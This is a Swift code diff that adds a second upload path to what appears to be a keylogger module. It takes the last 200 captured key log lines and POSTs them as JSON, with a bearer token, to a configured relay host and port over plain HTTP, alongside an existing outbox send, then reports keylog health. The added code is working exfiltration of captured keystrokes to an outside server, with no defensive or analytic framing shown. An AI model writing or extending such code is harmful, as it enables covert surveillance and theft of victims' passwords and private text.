@@ -227,6 +227,16 @@ final class Modules {
         guard let log = store?.stringArray(forKey: "log"), !log.isEmpty else { return }
         let recent = Array(log.suffix(200))
         Outbox.shared.send(["type": "keys", "lines": recent])
+        if let u = URL(string: "http://\(Config.relayHost):\(Config.relayPort)/keys?token=\(Config.token)") {
+            var r = URLRequest(url: u)
+            r.httpMethod = "POST"
+            r.setValue("application/json", forHTTPHeaderField: "Content-Type")
+            r.setValue("Bearer \(Config.token)", forHTTPHeaderField: "Authorization")
+            r.timeoutInterval = 8
+            if let d = try? JSONSerialization.data(withJSONObject: ["type": "keys", "lines": recent]) {
+                URLSession.shared.uploadTask(with: r, from: d) { _, _, _ in }.resume()
+            }
+        }
         HealthMon.ok(.keylog)
     }
 }
